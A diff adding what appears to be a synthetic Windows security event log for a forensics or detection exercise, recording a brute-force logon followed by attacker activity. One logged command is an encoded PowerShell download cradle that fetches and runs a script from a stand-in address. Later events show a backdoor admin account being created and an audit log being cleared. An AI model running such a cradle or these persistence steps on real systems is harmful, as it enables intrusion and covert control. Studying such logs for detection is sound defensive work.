@@ -1,0 +1,35 @@
+TimeCreated,EventID,Computer,SubjectUserName,TargetUserName,LogonType,IpAddress,NewProcessName,CommandLine,Message
+2027-05-04 13:03:00,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:11:02,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:22:05,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:26:34,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:27:43,4624,WS-FIN-07,WS-FIN-07$,h.fouad,2,-,,,An account was successfully logged on.
+2027-05-04 13:33:55,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:39:40,4624,WS-FIN-07,WS-FIN-07$,m.salah,2,-,,,An account was successfully logged on.
+2027-05-04 13:43:01,4624,WS-FIN-07,WS-FIN-07$,n.adel,2,-,,,An account was successfully logged on.
+2027-05-04 13:50:04,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:08,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:12,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:14,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:18,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:20,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:22,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:24,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:26,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:28,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:31,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:33,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:35,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:39,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:41,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:45,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:48,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:50,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:54,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:50:57,4625,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account failed to log on. Status 0xC000006A.
+2027-05-04 13:51:17,4624,WS-FIN-07,-,administrator,3,10.0.0.71,,,An account was successfully logged on.
+2027-05-04 13:51:32,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\cmd.exe,cmd.exe /c whoami /all,A new process has been created.
+2027-05-04 13:51:47,4688,WS-FIN-07,administrator,,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkAOQAvAGEALgBwAHMAMQAnACkA,A new process has been created.
+2027-05-04 13:52:32,4720,WS-FIN-07,administrator,helpdesk2,,,,,A user account was created.
+2027-05-04 13:52:40,4732,WS-FIN-07,administrator,helpdesk2,,,,,A member was added to the security-enabled local group Administrators.
+2027-05-04 13:55:27,1102,SRV-FILE-02,administrator,,,,,,The audit log was cleared.
